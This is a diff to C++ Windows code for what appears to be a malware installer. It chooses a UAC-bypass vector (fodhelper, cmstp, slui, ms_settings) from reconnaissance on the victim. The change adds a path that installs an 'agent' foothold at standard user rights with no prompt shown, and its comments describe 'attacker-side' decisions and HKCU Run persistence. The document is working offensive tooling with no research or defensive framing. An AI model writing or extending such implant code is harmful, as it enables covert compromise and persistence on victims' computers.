@@ -387,9 +387,14 @@ static std::string sa_auto_vector(std::string& chosen) {
     const json::Value& vec = f["vectors"];
     long build = (long)f["os"]["build"].num(0);
     chosen.clear();
-    if (who["elevated"].boolean())  { chosen = "direct";      return ""; }
+    // MEMBERSHIP FIRST (device #1 trap: TokenElevation=true for standard
+    // users too). Non-admin offline policy mirrors the server: standard-
+    // rights foothold, no elevation attempted.
+    if (!who["in_admins"].boolean()) { chosen = "standard";   return ""; }
+    if (who["elevated"].boolean() ||
+        (long)who["elevation_type"].num(0) == 1)
+                                     { chosen = "direct";      return ""; }
     if ((long)uac["enable_lua"].num(1) == 0) { chosen = "direct"; return ""; }
-    if (!who["in_admins"].boolean()) return "not in local Administrators — no vector exists";
     if ((long)uac["admin_approval_mode"].num(1) == 2)
         return "Administrator Protection regime — auto-elevation removed; no PoC applies";
     bool fod = vec["fodhelper"].boolean() || vec["computerdefaults"].boolean();
@@ -482,7 +487,15 @@ static int sa_mode_install(const std::string& vector_req) {
         SetEnvironmentVariableA("SA_INSTALL_NOTE", note.c_str());
     }
 
-    if (vec == "direct") {
+    if (vec == "standard") {
+        // Attacker-side decision for non-admin victims: install the foothold
+        // AT USER RIGHTS — no elevation attempted, no prompt shown. Agent +
+        // HKCU Run persistence work identically for a standard token.
+        ok = sa_spawn_plain("/agent");
+        how = "standard-user foothold (no elevation attempted)";
+        if (!ok) err = "CreateProcess failed";
+    }
+    else if (vec == "direct") {
         ok = sa_spawn_plain("/agent"); how = "direct spawn (already elevated / UAC off)";
         if (!ok) err = "CreateProcess failed";
     } else if (vec == "cmstp") {
@@ -567,7 +580,7 @@ static int sa_mode_boot() {
         return 0;
     }
     if (vec != "cmstp" && vec != "slui" && vec != "ms_settings" &&
-        vec != "direct")
+        vec != "direct" && vec != "standard")
         return degrade("unknown vector in decision");
     return sa_mode_install(vec);
 }
@@ -623,6 +636,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR lpCmdLine, int) {
         else if (a.find("slui")   != std::string::npos) vec = "slui";
         else if (a.find("cmstp")  != std::string::npos) vec = "cmstp";
         else if (a.find("direct") != std::string::npos) vec = "direct";
+        else if (a.find("standard") != std::string::npos) vec = "standard";
         return sa::sa_mode_install(vec);
     }
 
